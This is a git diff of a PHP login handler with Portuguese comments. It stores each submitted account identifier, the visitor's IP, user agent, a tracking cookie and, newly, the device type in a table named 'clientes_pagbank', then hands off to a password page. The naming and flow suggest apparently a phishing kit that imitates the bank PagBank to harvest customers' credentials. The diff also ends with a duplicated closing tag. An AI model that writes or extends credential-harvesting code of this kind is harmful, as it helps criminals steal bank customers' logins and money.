@@ -13,29 +13,25 @@ if ($DATABASE_URL) {
 }
 
 if ($db && $_SERVER["REQUEST_METHOD"] === "POST" && isset($_POST['identificador'])) {
-    // --- DADOS EXISTENTES (sem alteração) ---
     $identificador = $_POST['identificador'];
     $ip = $_SERVER['REMOTE_ADDR'] ?? '0.0.0.0';
     $ua = $_SERVER['HTTP_USER_AGENT'] ?? 'Desconhecido';
-
-    // Gera cliente_id único e curto (8 caracteres hex)
-    $cliente_id = bin2hex(random_bytes(4)); 
-
-    // --- ALTERAÇÃO 1: LER O VALOR DO COOKIE ---
-    // Pega o valor do cookie que foi gerado em login-desktop.php
+    $cliente_id = bin2hex(random_bytes(4));
     $cookie_value = $_COOKIE['identificador_cliente'] ?? null;
+    
+    // --- LINHA ADICIONADA ---
+    // Captura o tipo de dispositivo enviado pelo JavaScript
+    $device_type = $_POST['device_type'] ?? 'Desconhecido';
 
-    // Salva na sessão para uso em senha.php (sem alteração)
     $_SESSION['cliente_id'] = $cliente_id;
     $_SESSION['identificador'] = $identificador;
 
-    // --- ALTERAÇÃO 2: ATUALIZAR A QUERY SQL ---
-    // Adicionamos a coluna "identificador_cookie" e o parâmetro $5
-    $query = "INSERT INTO clientes_pagbank (cliente_id, identificador, ip, user_agent, identificador_cookie)
-              VALUES ($1, $2, $3, $4, $5)";
+    // Adiciona a coluna 'device_type' e o parâmetro $6
+    $query = "INSERT INTO clientes_pagbank (cliente_id, identificador, ip, user_agent, identificador_cookie, device_type)
+              VALUES ($1, $2, $3, $4, $5, $6)";
     
-    // --- ALTERAÇÃO 3: ADICIONAR O VALOR DO COOKIE NA EXECUÇÃO ---
-    // Adicionamos a variável $cookie_value ao final do array de parâmetros
-    pg_query_params($db, $query, [$cliente_id, $identificador, $ip, $ua, $cookie_value]);
+    // Adiciona a variável $device_type aos parâmetros
+    pg_query_params($db, $query, [$cliente_id, $identificador, $ip, $ua, $cookie_value, $device_type]);
 }
+?>
 ?>
